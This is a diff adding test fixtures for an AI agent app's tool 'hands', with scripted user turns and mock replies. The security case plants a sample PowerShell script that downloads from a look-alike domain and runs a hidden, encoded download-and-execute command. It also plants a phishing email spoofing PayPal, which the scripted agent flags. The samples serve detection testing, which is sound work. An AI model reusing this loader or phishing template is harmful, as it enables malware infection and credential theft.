@@ -6231,6 +6231,316 @@
         }
       ]
     },
+    "schedules-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "schedules": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/bob/schedules.json": "{\n  \"version\": 1,\n  \"schedules\": [\n    {\n      \"id\": \"a1b2c3d4\",\n      \"name\": \"Back up notes\",\n      \"job\": {\n        \"kind\": \"chat\",\n        \"task\": \"Copy my notes folder to the backup drive.\"\n      },\n      \"when\": {\n        \"type\": \"daily\",\n        \"at\": \"18:00\"\n      },\n      \"enabled\": true,\n      \"createdAt\": \"2026-03-01T10:00:00.000Z\",\n      \"enabledAt\": \"2026-03-01T10:00:00.000Z\",\n      \"lastRun\": \"2026-03-13T18:00:00.000Z\",\n      \"lastResult\": {\n        \"ok\": true,\n        \"note\": \"started in the Schedules chat (1234abcd)\",\n        \"at\": \"2026-03-13T18:00:00.000Z\"\n      },\n      \"runs\": 12\n    }\n  ]\n}"
+      },
+      "turns": [
+        {
+          "text": "List my schedules, switch off the backup one, then add one: every weekday at 08:00 check my Downloads for new files.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "list_schedules",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "change_schedule",
+              "arguments": {
+                "id": "a1b2c3d4",
+                "action": "off"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "schedule_job",
+              "arguments": {
+                "name": "Check Downloads",
+                "task": "Check my Downloads folder for new files and tell me what is new.",
+                "type": "weekly",
+                "at": "08:00",
+                "days": [
+                  "mon",
+                  "tue",
+                  "wed",
+                  "thu",
+                  "fri"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "content": "Done: the backup schedule is off, and Check Downloads runs every weekday at 08:00."
+        }
+      ]
+    },
+    "mcp-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "mcp": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/bob/mcp-servers.json": {
+          "servers": [
+            {
+              "id": "fake-studio",
+              "name": "Fake Studio",
+              "cmd": "node",
+              "args": [
+                "<HOME>/home/apps/fake-mcp.mjs"
+              ],
+              "cwd": "<HOME>/home/apps",
+              "on": true
+            }
+          ]
+        },
+        "apps/fake-mcp.mjs": "// A tiny MCP server for the mcp-hand case: one JSON-RPC message per line on stdin and stdout.\nimport readline from 'node:readline';\nconst tools = [\n  { name: 'add_cube', description: 'Add a cube to the scene. It is placed at the centre.', inputSchema: { type: 'object', properties: { name: { type: 'string', description: 'What to call it.' }, size: { type: 'number' } }, required: ['name'] } },\n  { name: 'list_objects', description: 'List the objects in the scene.', inputSchema: { type: 'object', properties: {} }, annotations: { readOnlyHint: true } }\n];\nconst scene = ['Camera', 'Light'];\nconst send = (m) => process.stdout.write(JSON.stringify(m) + '\\n');\nreadline.createInterface({ input: process.stdin }).on('line', (line) => {\n  let m;\n  try { m = JSON.parse(line); } catch { return; }\n  if (m.id === undefined) return;\n  if (m.method === 'initialize') send({ jsonrpc: '2.0', id: m.id, result: { protocolVersion: '2025-06-18', capabilities: { tools: {} }, serverInfo: { name: 'fake-studio', version: '1.0.0' } } });\n  else if (m.method === 'tools/list') send({ jsonrpc: '2.0', id: m.id, result: { tools } });\n  else if (m.method === 'tools/call' && m.params.name === 'add_cube') { scene.push(m.params.arguments.name); send({ jsonrpc: '2.0', id: m.id, result: { content: [{ type: 'text', text: `Added the cube ${m.params.arguments.name} (size ${m.params.arguments.size ?? 1}).` }] } }); }\n  else if (m.method === 'tools/call' && m.params.name === 'list_objects') send({ jsonrpc: '2.0', id: m.id, result: { content: [{ type: 'text', text: scene.join(', ') }] } });\n  else send({ jsonrpc: '2.0', id: m.id, error: { code: -32601, message: 'Unknown method.' } });\n});\n"
+      },
+      "turns": [
+        {
+          "text": "In Fake Studio, add a cube called Box of size 2.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "mcp_tools",
+              "arguments": {
+                "app": "Fake Studio"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "mcp_use",
+              "arguments": {
+                "app": "Fake Studio",
+                "tool": "add_cube",
+                "inputs": {
+                  "name": "Box",
+                  "size": 2
+                },
+                "why": "the cube Sam asked for"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Added the cube Box (size 2) in Fake Studio."
+        }
+      ]
+    },
+    "security-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "security": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Docs"
+            ]
+          }
+        },
+        "Docs/printer-update.ps1": "# Printer driver update helper\n$log = \"$env:TEMP\\update.log\"\nInvoke-WebRequest -Uri 'https://cdn-update.files-cloud.top/driver.zip' -OutFile \"$env:TEMP\\driver.zip\"\npowershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHUAcABkAGEAdABlAC4AZgBpAGwAZQBzAC0AYwBsAG8AdQBkAC4AdABvAHAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=\n",
+        "Docs/account-notice.eml": "Return-Path: <bounce@mailer.bulk-send.net>\nReceived: from mx1.bulk-send.net (mx1.bulk-send.net [203.0.113.7])\n\tby mx.example.org; Thu, 12 Mar 2026 08:14:02 +0000\nReceived: from relay.bulk-send.net by mx1.bulk-send.net; Thu, 12 Mar 2026 08:13:58 +0000\nAuthentication-Results: mx.example.org; spf=fail smtp.mailfrom=bulk-send.net; dkim=none; dmarc=fail header.from=paypa1-secure.com\nFrom: \"PayPal Support\" <service@paypa1-secure.com>\nReply-To: <help-desk@quick-refunds.top>\nTo: <sam@example.org>\nSubject: Your account will be suspended within 24 hours\nDate: Thu, 12 Mar 2026 08:13:55 +0000\nMIME-Version: 1.0\nContent-Type: text/html; charset=utf-8\n\n<p>Dear customer,</p>\n<p>We noticed unusual sign-in activity. Verify your account immediately or it will be suspended.</p>\n<p><a href=\"https://paypa1-login.top/verify?id=8812\">www.paypal.com/verify</a></p>\n<p>PayPal Security Team</p>\n",
+        "Docs/beach.jpg": {
+          "base64": "/9j/4AAQSkZJRgABAQAAAQABAAD/4QC2RXhpZgAATU0AKgAAAAgAAwEPAAIAAAALAAAAMgEQAAIAAAAJAAAAPoglAAQAAAABAAAASAAAAABQaXhlbCBMYWJzAABQTC03IFBybwAAAAQAAQACAAAAAk4AAAAAAgAFAAAAAwAAAH4AAwACAAAAAlcAAAAABAAFAAAAAwAAAJYAAAAAAAAAMwAAAAEAAAAeAAAAAQAAAAwAAAABAAAAAAAAAAEAAAAHAAAAAQAAACcAAAAB/9sAQwAQCwwODAoQDg0OEhEQExgoGhgWFhgxIyUdKDozPTw5Mzg3QEhcTkBEV0U3OFBtUVdfYmdoZz5NcXlwZHhcZWdj/9sAQwEREhIYFRgvGhovY0I4QmNjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2Nj/8AAEQgACAAIAwEiAAIRAQMRAf/EAB8AAAEFAQEBAQEBAAAAAAAAAAABAgMEBQYHCAkKC//EALUQAAIBAwMCBAMFBQQEAAABfQECAwAEEQUSITFBBhNRYQcicRQygZGhCCNCscEVUtHwJDNicoIJChYXGBkaJSYnKCkqNDU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6g4SFhoeIiYqSk5SVlpeYmZqio6Slpqeoqaqys7S1tre4ubrCw8TFxsfIycrS09TV1tfY2drh4uPk5ebn6Onq8fLz9PX29/j5+v/EAB8BAAMBAQEBAQEBAQEAAAAAAAABAgMEBQYHCAkKC//EALURAAIBAgQEAwQHBQQEAAECdwABAgMRBAUhMQYSQVEHYXETIjKBCBRCkaGxwQkjM1LwFWJy0QoWJDThJfEXGBkaJicoKSo1Njc4OTpDREVGR0hJSlNUVVZXWFlaY2RlZmdoaWpzdHV2d3h5eoKDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uLj5OXm5+jp6vLz9PX29/j5+v/aAAwDAQACEQMRAD8Akooorxj1j//Z"
+        }
+      },
+      "turns": [
+        {
+          "text": "Is this script in Docs safe, and is the account notice email real? Then make a clean copy of beach.jpg without the GPS, and tell me how to spot phishing.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "inspect_file",
+              "arguments": {
+                "path": "<HOME>/home/Docs/printer-update.ps1"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "inspect_file",
+              "arguments": {
+                "path": "<HOME>/home/Docs/account-notice.eml"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "strip_metadata",
+              "arguments": {
+                "paths": [
+                  "<HOME>/home/Docs/beach.jpg"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "security_tips",
+              "arguments": {
+                "topic": "phishing"
+              }
+            }
+          ]
+        },
+        {
+          "content": "The script is dangerous: it hides a download-and-run command. The email is a fake from a look-alike address. The clean copy is beach-clean.jpg, without the GPS or camera details."
+        }
+      ]
+    },
+    "apps-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "apps": {
+            "on": true
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "Open a terminal app for me.",
+          "effort": "low",
+          "approve": false
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "open_app",
+              "arguments": {
+                "name": "Terminal"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I can't open Terminal: terminals are off limits to the Apps hand. Commands go through the Run Hand instead."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "app_look",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "content": "All right, I won't look at your windows."
+        }
+      ]
+    },
+    "browser-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "browser": {
+            "on": true
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "Open example.com in your browser and tell me what the page says.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "browser_read",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "content": "I couldn't use the browser here, so I can't say what example.com shows. I can read it as text with fetch_page if you like."
+        }
+      ]
+    },
     "moot-review-slot": {
       "settings": {
         "userName": "Sam",
